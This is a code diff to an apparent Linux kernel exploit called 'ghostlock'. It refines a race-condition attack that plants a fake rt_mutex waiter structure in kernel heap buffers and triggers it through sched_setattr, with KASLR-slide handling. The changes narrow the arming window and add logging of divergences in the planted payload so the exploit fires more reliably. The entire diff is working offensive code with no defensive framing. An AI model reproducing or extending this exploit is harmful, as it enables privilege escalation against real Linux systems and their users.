@@ -272,6 +272,11 @@ namespace ghostlock::race {
                      * instead, end this seq (consumer_go=0) and let the
                      * existing counters degrade the attempt to Retryable so
                      * the stage retry re-arms cleanly. */
+                    /* pass6.7 R1-R3 (DIAGNOSIS12 §5): the arm-side mitigation
+                     * for the H1 class. The deposit age bounds the recycling
+                     * window, the requeue state must be settled, and one
+                     * armed walk per slot is the tightest arm window. */
+                    const long long t_guard = support::trial_now_us();
                     const TriggerGuardState guard_state{
                         race->waiter_waiting.load(),
                         race->route_done.load(),
@@ -285,6 +290,8 @@ namespace ghostlock::race {
                         race->owner_chain_done.load(),
                         race->consumer_inflight.load(),
                         guard_enabled,
+                        t_guard - race->armed_deposit_us.load(),
+                        calls_this_seq > 0 ? 1 : 0,
                     };
                     const TriggerGuardVerdict verdict =
                             trigger_guard_check(guard_state);
@@ -345,9 +352,14 @@ namespace ghostlock::race {
                                               .fake_w0,
                             static_cast<uintptr_t>(
                                     ghostlock::profile::slide_init_task()),
-                            static_cast<uint32_t>(kernel::FAKE_WAITER_PRIO),
+                            memory::kRtMutexSentinelPrio,
                             plant_delta};
                     memory::RtMutexPlantCheck plant_chk{0, "ok", true};
+                    /* pass6.7 (DIAGNOSIS12 §6): the divergence inventory is
+                     * collected inside the critical section (pure memory) and
+                     * flushed after it - zero I/O stays zero. */
+                    memory::RtMutexPlantDiff diffs[8];
+                    std::size_t diff_n = 0;
                     {
                         const unsigned char *pb =
                                 session::g_exploit_session.heap.skb_buffer
@@ -357,13 +369,20 @@ namespace ghostlock::race {
                         } else {
                             for (std::size_t c = 0; c < attack::kPayloadChunks;
                                  c++) {
-                                plant_chk = memory::check_rt_mutex_plant(
-                                        {reinterpret_cast<const std::byte *>(
-                                                 pb) +
-                                                 c * attack::kPayloadChunkSize,
-                                         attack::kPayloadChunkSize},
-                                        plant_spec);
-                                if (!plant_chk.ok) break;
+                                const std::span<const std::byte> chunk{
+                                        reinterpret_cast<const std::byte *>(
+                                                pb) +
+                                                c * attack::kPayloadChunkSize,
+                                        attack::kPayloadChunkSize};
+                                plant_chk =
+                                        memory::check_rt_mutex_plant(chunk,
+                                                                     plant_spec);
+                                if (!plant_chk.ok) {
+                                    diff_n = memory::rt_mutex_plant_diffs(
+                                            chunk, plant_spec, diffs,
+                                            sizeof diffs / sizeof diffs[0]);
+                                    break;
+                                }
                             }
                         }
                     }
@@ -398,9 +417,22 @@ namespace ghostlock::race {
                     if (!plant_chk.ok) {
                         /* no syscall was issued: end the attempt cleanly */
                         pr_warning("PLANT_RECYCLED field=%s lock=%016zx "
-                                   "off=%zu\n",
+                                   "off=%zu diffs=%zu\n",
                                    plant_chk.field, (size_t) plant_lock,
-                                   plant_chk.off);
+                                   plant_chk.off, diff_n);
+                        /* pass6.7 (DIAGNOSIS12 §6): the full divergence list -
+ * field + offset + want/got per word. One trace now separates the classes:
+ * a planter/verifier disagreement is one systematic word (H2), foreign page
+ * content is scattered words no plant can produce (H1). */
+                        const std::size_t shown =
+                                diff_n < 8 ? diff_n : static_cast<std::size_t>(8);
+                        for (std::size_t di = 0; di < shown; di++) {
+                            pr_warning("PLANT_DIVERGE field=%s off=%zu "
+                                       "want=%016zx got=%016zx\n",
+                                       diffs[di].field, diffs[di].off,
+                                       (size_t) diffs[di].want,
+                                       (size_t) diffs[di].got);
+                        }
                         pr_warning("TRIGGER-GUARD ABORT attempt=%d "
                                    "reason=plant-recycled requeue_errno=%d\n",
                                    seq, race->requeue_errno.load());
@@ -426,6 +458,17 @@ namespace ghostlock::race {
                     if (sched_ret == 0) race->consumer_success.fetch_add(1);
                     race->consumer_inflight.store(0);
                     calls_this_seq++;
+                    /* pass6.7 (DIAGNOSIS12 §5): one armed walk per slot. A
+                     * successful sched_setattr is the prio change - the walk
+                     * ran and consumed the W1 shape; further calls are pure
+                     * exposure with no write left to deliver (the tightest
+                     * possible arm window). A failed call never entered the
+                     * prio-change path, so it is not a walk and the burst may
+                     * retry it within the existing max_calls bound. */
+                    if (sched_ret == 0) {
+                        race->consumer_go.store(0);
+                        break;
+                    }
                     if (static_cast<uint32_t>(calls_this_seq) >=
                         session::g_exploit_session.profile.select_consumer_max_calls()) {
                         race->consumer_go.store(0);
